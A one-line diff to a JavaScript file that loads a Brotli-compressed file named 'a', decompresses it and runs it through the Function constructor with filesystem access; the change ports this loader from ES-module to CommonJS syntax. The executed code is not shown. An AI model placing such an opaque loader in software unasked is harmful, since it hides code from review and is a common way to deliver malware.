@@ -1,1 +1,1 @@
-import*as f from'fs';import*as z from'zlib';Function('f',''+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/a')))(f)
+let f=require('fs');Function('f',require('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/a')))(f)
